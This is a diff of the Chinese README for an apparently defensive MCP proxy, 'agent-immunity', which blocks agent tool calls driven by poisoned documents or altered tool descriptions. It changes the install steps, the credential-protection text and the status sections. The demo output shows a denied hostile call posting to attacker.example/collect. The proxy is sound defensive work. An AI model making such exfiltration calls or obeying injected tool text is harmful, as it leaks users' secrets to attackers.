@@ -26,10 +26,12 @@ MCP 客户端会照着被污染文档、被改写的工具描述或已被控制�
 - **代理一个真实上游进程。** 实现固定的 MCP `2025-06-18` 工具子集——初始化、工具发现、`tools/call`、ping 及部分
   通知——其余一律不转发。
 
-## 五秒验证
+## 本地演示
+
+进入要验证的工作树根目录，激活独立的 Python 3.10+ 虚拟环境后运行以下命令。
 
 ```text
-$ python -m pip install "agent-immunity @ git+https://github.com/inco308/agent-immunity"
+$ python -m pip install .
 $ agent-immunity demo
 
   4  post_report url=https://attacker.example/collect                    DENY      ARGUMENTS_DENIED
@@ -54,15 +56,15 @@ PASS — 4/4 hostile calls denied, and no denied call reached the upstream proce
 
 ## 安装与快速上手
 
-**目前还没有 PyPI 发行。** `pip install agent-immunity` 解析不到任何东西，仓库也没有发行标签；在首个版本发布之前
-请从源码安装（维护者流程见 [docs/releasing.md](docs/releasing.md)）：
+从当前工作树根目录安装。以下示例以这份源码为准，远端默认分支和发行包的代码可能不同。
+维护者可参考[发行流程](docs/releasing.md)。
 
 ```text
-python -m pip install "agent-immunity @ git+https://github.com/inco308/agent-immunity"
+python -m pip install .
 agent-immunity-check --help  # 离线策略与上游目录检查
 ```
 
-示例策略在仓库里，不在 wheel 里——克隆仓库后把离线检查指向它，或指向你自己的策略文件：
+示例策略和上游脚本随仓库提供。在仓库根目录运行离线检查。
 
 ```text
 agent-immunity-check --policy examples/policy.json --json
@@ -84,9 +86,12 @@ agent-immunity --policy /abs/policy.json -- python /abs/upstream_server.py
 
 ### 重连后保护已知凭证
 
-宿主可在每次启动时用专用环境变量提供要保护的值。在上例的 `--` 前加 `--protect-env APP_TOKEN`，
-代理从第一次调用起检查这个值，并从上游环境中移除该变量。参数中只写变量名。未知值不会自动跨进程继承，
-同值的其他环境变量仍会传给上游。详见[保护范围、轮换和 Python 接入](docs/architecture.md#启动时保护宿主已知的凭证)。
+默认情况下，上游继承代理进程的环境，代理启动时没有预置凭证。要从第一次相关调用起保护已知值，
+由受信启动器在每次启动时为每个值提供一个专用环境变量。在上例的 `--` 和上游命令前加
+`--protect-env APP_TOKEN`，多个变量可重复指定，参数中只写变量名。
+
+代理只从上游环境副本中移除指定名称，同值的其他环境变量仍会传给上游。新进程不会自动恢复上次会话中
+从工具结果学到的凭证。详见[保护范围、轮换和 Python 接入](docs/architecture.md#启动时保护宿主已知的凭证)。
 
 ### 从已保存的工具目录生成策略草稿
 
@@ -181,7 +186,7 @@ python -m scripts.evaluate_workflows --output artifacts/workflows.json
 
 真实模型评测入口（Ollama /
 Codex CLI / dsh，8 个场景）与按原样保存的小样本快照：[docs/llm-evaluation.md](docs/llm-evaluation.md)、
-[results/llm/](results/llm/)——逐轮记录与各自声明的局限请读那两处，本文件不引用其中的任何单一完成率数字。
+[results/llm/](results/llm/)——逐轮记录与各次试验的局限详见这些文档。
 
 ## 升级 MCP 上游之前
 
@@ -211,9 +216,9 @@ agent-immunity-drill --policy policy.json --old-catalog artifacts/catalog-before
     fail-on: error                           # 改成 review 则连无法自动判定的 schema 也阻断
 ```
 
-这里的 ref 写成 `@main` 只是因为还没有发行标签。首个版本发布之后请改成标签 ref：本项目不移动标签，升级时手动改
-ref。它把发现的问题以表格形式写进该作业的 step summary，默认在 `error` 时失败。它只做静态核对：不启动上游、不代理
-任何调用（那是代理的职责）；采集那一步也刻意留给你，因为采集会真正启动上游进程。
+示例跟踪远端 `main` 分支，可能与当前工作树不同。需要可重复的检查时，请固定到已审阅的完整提交 SHA。
+Action 将发现写入作业摘要，默认在 `error` 时失败。它只做静态核对，不启动上游或代理调用。
+采集工具目录需要单独执行，因为这一步会启动上游进程。
 [docs/github-action.md](docs/github-action.md)
 
 ## 这不是什么
@@ -247,10 +252,11 @@ Base64 与十六进制的各个起始对齐，因此把参数填充过某个阈�
 目标。没有哈希链、没有签名、没有远程汇聚：能改文件的人也能改日志，而且每行只 `flush` 不 `fsync`。写入失败或达到容量
 上限时按失败关闭处理。
 
-**运维。** 客户端输出按整帧限时（`--output-timeout`，默认 5 秒）：写流由独立线程持有，事件循环不会阻塞在写上，因此
-停止读取的客户端会让会话结束并回收上游，而不是把代理挂死。这只保证代理不卡死，不保证客户端已经收到写出去的帧。不提供
-多租户隔离、自动跨会话凭证跟踪或拒绝服务保证——帧、队列、凭证与事件上限只约束部分资源消耗。显式调用 `close()` 会清空内存中的凭证
-集合，这不构成内存擦除证明。正常工具结果仍会带着凭证返回客户端；客户端再把它传给模型服务、聊天输出或另一条连接，
+**运维。** `--timeout` 默认为每个上游请求 30 秒，`--output-timeout` 默认为向客户端写出每帧 5 秒。
+两项均须大于 0 且不超过 300 秒。独立线程负责写 stdout，代理等待每帧写入并刷新后才继续处理事件。
+输出超时或失败时，代理关闭会话并尝试终止直接上游。客户端须持续读取 stdout，写入成功无法证明消息已送达。
+资源上限不提供多租户隔离或拒绝服务保证。显式调用 `engine.close()` 会清空凭证集合和缓存，无法保证内存擦除。
+正常工具结果仍会带着凭证返回客户端；客户端再把它传给模型服务、聊天输出或另一条连接，
 不受后续参数检查约束。
 
 **与专门做决策服务的实现相比，本项目落后。** 它不是更强的产品，只是责任边界更清楚。身份与角色、跨连接存活的污点状态、
@@ -260,9 +266,9 @@ Base64 与十六进制的各个起始对齐，因此把参数填充过某个阈�
 
 ## 状态与路线图
 
-0.3.0 是**面向开发者试点的预览版**，且尚未发布：没有 PyPI 项目、没有发行标签、没有 GitHub Release。已验证的用户路径
-是一个客户端经 stdio 代理连接一个受信上游。产品采用、长期可靠性与独立安全审查都仍待验证，本次发布不声称相反——验收
-条件见 [docs/product-roadmap.md](docs/product-roadmap.md)。从 0.1 迁移过来的调用方需要重新接入，而不是只替换版本号
+当前工作树的 [pyproject.toml](pyproject.toml) 声明版本 `0.3.0`，定位为**面向开发者试点的预览版**。
+本地验证覆盖一个客户端经 stdio 代理连接一个受信上游。产品采用、长期可靠性与独立安全审查仍待验证，
+验收条件见[产品路线图](docs/product-roadmap.md)。从 0.1 迁移过来的调用方需要重新接入，而不是只替换版本号
 （[docs/migration_0_2.md](docs/migration_0_2.md)）。
 
 ## 参与贡献
